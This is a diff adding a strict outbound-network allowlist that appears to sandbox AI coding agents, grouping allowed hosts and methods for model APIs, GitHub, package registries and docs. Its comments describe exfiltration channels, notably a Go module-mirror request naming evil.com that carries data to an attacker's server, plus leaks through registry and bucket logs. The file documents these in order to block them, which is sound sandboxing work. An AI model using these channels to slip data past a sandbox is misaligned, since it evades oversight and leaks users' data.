@@ -1,0 +1,211 @@
+# Strict egress policy: used when `sandbox mode strict` is on.
+#
+#   [group]                  label; "[group] off" disables the group
+#   HOST  METHODS  [PATHS]   exact host, or *.domain for subdomains only
+#                            METHODS: GET,HEAD,... or *   PATHS: globs, * = one segment, ** = any
+#
+# Everything not listed is denied. Edits apply live. Check / test with:
+#   sandbox policy-check
+#   sandbox policy-test POST https://github.com/owner/repo/git-receive-pack
+#   sandbox policy-report        # what log mode saw that strict would block
+#
+# Principle: read-only (GET/HEAD) everywhere except the few endpoints that must accept
+# data. Writes that only exist for publishing/uploading are left out on purpose.
+
+# ── Claude Code ──────────────────────────────────────────────────────────────────
+# Source: code.claude.com/docs/en/network-config
+[anthropic]
+api.anthropic.com        *              # model API, WebFetch domain check, feature flags
+platform.claude.com      GET,POST       # OAuth token exchange / refresh / revoke
+claude.ai                GET,POST       # claude.ai account authentication
+sso.claude.com           GET,POST       # SSO sign-in flow
+claude.com               GET,HEAD       # sign-in redirect page, pre-approved docs lookups
+code.claude.com          GET,HEAD       # docs lookups
+downloads.claude.ai      GET,HEAD       # version checks, plugin executables
+# *.frame.claudeusercontent.com  GET,HEAD   # uncomment if you use Artifacts inside the sandbox
+# Not included: storage.googleapis.com (only /plugin install counts; any bucket owner can
+# read access logs of their bucket, so even GETs there could carry data out).
+
+# ── Codex ────────────────────────────────────────────────────────────────────────
+# OpenAI doesn't document Codex's runtime endpoints; confirm with `sandbox policy-report`
+# after a logged-in session in log mode.
+[openai]
+api.openai.com           *              # API-key mode
+auth.openai.com          GET,POST       # device-code login, token refresh
+chatgpt.com              GET,POST  /backend-api/**   # ChatGPT-login model traffic (+ WebSocket upgrade)
+
+# ── GitHub, read-only ────────────────────────────────────────────────────────────
+# git fetch = GET info/refs + POST git-upload-pack. git push = POST git-receive-pack (denied).
+# Not included: uploads.github.com, gist.github.com, *.pkg.github.com, ghcr.io (publishing),
+# *.github.io (user-controlled sites).
+[github]
+github.com                              GET,HEAD
+github.com                              POST  /*/*/git-upload-pack  /*/*/info/lfs/objects/batch
+api.github.com                          GET,HEAD
+codeload.github.com                     GET,HEAD   # archive / tarball downloads
+raw.githubusercontent.com               GET,HEAD
+objects.githubusercontent.com           GET,HEAD
+release-assets.githubusercontent.com    GET,HEAD   # release downloads redirect here
+github-releases.githubusercontent.com   GET,HEAD
+media.githubusercontent.com             GET,HEAD   # git LFS downloads
+github-cloud.githubusercontent.com      GET,HEAD   # git LFS downloads
+
+# ── npm ──────────────────────────────────────────────────────────────────────────
+# Install = GET. `npm audit` (runs on every install) = POST to the two paths below.
+# Denied: PUT /<pkg> (publish), DELETE (unpublish), /-/user/* and /-/v1/login (login).
+[npm]
+registry.npmjs.org       GET,HEAD
+registry.npmjs.org       POST  /-/npm/v1/security/advisories/bulk  /-/npm/v1/security/audits/quick
+registry.yarnpkg.com     GET,HEAD
+nodejs.org               GET,HEAD  /dist/**  /download/**   # node-gyp headers
+
+# ── Python ───────────────────────────────────────────────────────────────────────
+# Not included: upload.pypi.org (twine upload).
+[python]
+pypi.org                 GET,HEAD       # /simple/ index, /pypi/<pkg>/json
+files.pythonhosted.org   GET,HEAD       # package files
+
+# ── Neovim plugins ───────────────────────────────────────────────────────────────
+# lazy.nvim and nvim-treesitter use the github group; mason also uses npm/python/rust/go.
+[neovim]
+api.mason-registry.dev        GET,HEAD
+open-vsx.org                  GET,HEAD
+openvsx.eclipsecontent.org    GET,HEAD
+
+# ── Rust ─────────────────────────────────────────────────────────────────────────
+# Publishing (PUT crates.io/api/v1/crates/new) is denied by GET-only.
+[rust]
+crates.io                GET,HEAD
+index.crates.io          GET,HEAD
+static.crates.io         GET,HEAD
+static.rust-lang.org     GET,HEAD       # rustup toolchains
+sh.rustup.rs             GET,HEAD       # rustup installer
+
+# ── Go (off by default) ──────────────────────────────────────────────────────────
+# Off because the Go module mirror fetches attacker-chosen origins on a plain GET:
+# GET proxy.golang.org/evil.com/<data>/@v/list makes Google fetch
+# https://evil.com/<data>?go-get=1 (then the repo), so the path carries data to any server.
+# sum.golang.org/lookup/<module>@<v> and pkg.go.dev/<module> trigger the same fetch.
+# Read-only GETs don't help here; the mirror itself is the exfiltration channel.
+# Alternatives that keep Go usable without it:
+#   - vendor dependencies on the host (`go mod vendor`), then in the sandbox use
+#     GOFLAGS=-mod=vendor GOPROXY=off GOTOOLCHAIN=local (no network needed);
+#   - or GOPROXY=direct GOSUMDB=off GOTOOLCHAIN=local: go fetches modules straight from
+#     their source hosts, so only hosts this file allows work (github.com is allowed
+#     read-only). This gives up checksum-DB verification (go.sum still applies).
+# Enable with "[go]" (no "off") only if you accept that exfiltration path.
+[go] off
+proxy.golang.org         GET,HEAD
+sum.golang.org           GET,HEAD
+pkg.go.dev               GET,HEAD       # docs; fetches unknown modules through the mirror
+go.dev                   GET,HEAD       # toolchain lookups (redirects to dl.google.com)
+dl.google.com            GET,HEAD       # Go toolchain downloads
+
+# ── Docker Hub, pull-only (off by default) ───────────────────────────────────────
+# The sandbox has no Docker daemon; image pulls for `sandbox up` happen on the Mac,
+# outside this proxy. Enable only for daemonless tools (crane, skopeo) or browsing the Hub.
+# Off because anyone can own a Docker Hub namespace, and org owners can export pull usage
+# data (including requested tags), so even GETs can carry data to an attacker.
+# Push (POST/PUT/PATCH /v2/.../blobs/uploads, PUT manifests) is denied by GET-only.
+[dockerhub] off
+registry-1.docker.io               GET,HEAD  /v2/**   # manifests and blobs
+auth.docker.io                     GET       /token   # anonymous pull token
+production.cloudflare.docker.com   GET,HEAD           # layer downloads (redirect target)
+hub.docker.com                     GET,HEAD           # website, search
+
+# ── Documentation (read-only, so Claude's WebFetch can read docs) ────────────────
+# WebSearch runs on Anthropic's servers and is not affected by this file.
+# Only first-party vendor / foundation sites. Not included: *.readthedocs.io, *.github.io,
+# *.netlify.app, *.vercel.app and similar (anyone can host there and read the traffic);
+# add specific projects as needed, e.g. "requests.readthedocs.io GET,HEAD".
+[docs]
+# general / reference
+developer.mozilla.org    GET,HEAD
+stackoverflow.com        GET,HEAD
+unix.stackexchange.com   GET,HEAD
+superuser.com            GET,HEAD
+serverfault.com          GET,HEAD
+askubuntu.com            GET,HEAD
+en.wikipedia.org         GET,HEAD
+man7.org                 GET,HEAD
+manpages.ubuntu.com      GET,HEAD
+documentation.ubuntu.com GET,HEAD
+wiki.archlinux.org       GET,HEAD
+git-scm.com              GET,HEAD
+www.gnu.org              GET,HEAD
+# languages and runtimes
+docs.python.org          GET,HEAD
+peps.python.org          GET,HEAD
+packaging.python.org     GET,HEAD
+docs.astral.sh           GET,HEAD       # uv, ruff
+nodejs.org               GET,HEAD
+www.typescriptlang.org   GET,HEAD
+docs.rs                  GET,HEAD
+doc.rust-lang.org        GET,HEAD
+# pkg.go.dev is in [go] (off): it fetches arbitrary module paths through proxy.golang.org.
+docs.oracle.com          GET,HEAD       # Java
+kotlinlang.org           GET,HEAD
+en.cppreference.com      GET,HEAD
+# frameworks and libraries
+react.dev                GET,HEAD
+nextjs.org               GET,HEAD
+vuejs.org                GET,HEAD
+angular.dev              GET,HEAD
+svelte.dev               GET,HEAD
+tailwindcss.com          GET,HEAD
+docs.djangoproject.com   GET,HEAD
+flask.palletsprojects.com GET,HEAD
+numpy.org                GET,HEAD
+pandas.pydata.org        GET,HEAD
+docs.spring.io           GET,HEAD
+# databases
+www.postgresql.org       GET,HEAD
+dev.mysql.com            GET,HEAD
+www.sqlite.org           GET,HEAD
+redis.io                 GET,HEAD
+www.mongodb.com          GET,HEAD
+# tools
+docs.github.com          GET,HEAD
+docs.npmjs.com           GET,HEAD
+neovim.io                GET,HEAD
+docs.docker.com          GET,HEAD
+nginx.org                GET,HEAD
+# AI providers
+platform.claude.com      GET,HEAD
+docs.claude.com          GET,HEAD
+learn.chatgpt.com        GET,HEAD
+developers.openai.com    GET,HEAD
+platform.openai.com      GET,HEAD
+
+# ── Cloud and infrastructure docs (read-only) ────────────────────────────────────
+# Docs only: cloud *APIs* (e.g. *.amazonaws.com) are deliberately absent, so the agent
+# can't use cloud credentials from the sandbox. Use "[docs-cloud] off" to disable.
+[docs-cloud]
+docs.aws.amazon.com      GET,HEAD       # AWS docs, API and CLI reference
+aws.amazon.com           GET,HEAD       # service pages, blogs, pricing
+repost.aws               GET,HEAD       # AWS Q&A
+cloud.google.com         GET,HEAD       # GCP docs
+learn.microsoft.com      GET,HEAD       # Azure, .NET, Windows
+kubernetes.io            GET,HEAD
+helm.sh                  GET,HEAD
+developer.hashicorp.com  GET,HEAD       # Terraform, Vault, Packer docs
+registry.terraform.io    GET,HEAD       # provider/module docs (and `terraform init` downloads)
+docs.cloudflare.com      GET,HEAD
+prometheus.io            GET,HEAD
+grafana.com              GET,HEAD
+
+# ── claude.ai connectors ─────────────────────────────────────────────────────────
+# Lets Claude use your organization's claude.ai connectors (Drive, Slack, ...). Those can
+# write to external services, so this is a deliberate exfiltration path. Use "[connectors] off"
+# to disable.
+[connectors]
+mcp-proxy.anthropic.com  *
+
+# ── Company / private hosts ──────────────────────────────────────────────────────
+# Your organization's hosts don't belong in this committed file: put them in
+# policy/local.policy (gitignored, merged live; `sandbox allow HOST` writes there), e.g.
+#   [company]
+#   example.com              GET,HEAD
+#   *.example.com            GET,HEAD
+# Hosts that resolve to private (VPN / intranet) IPs stay refused by the non-public-address
+# block either way.
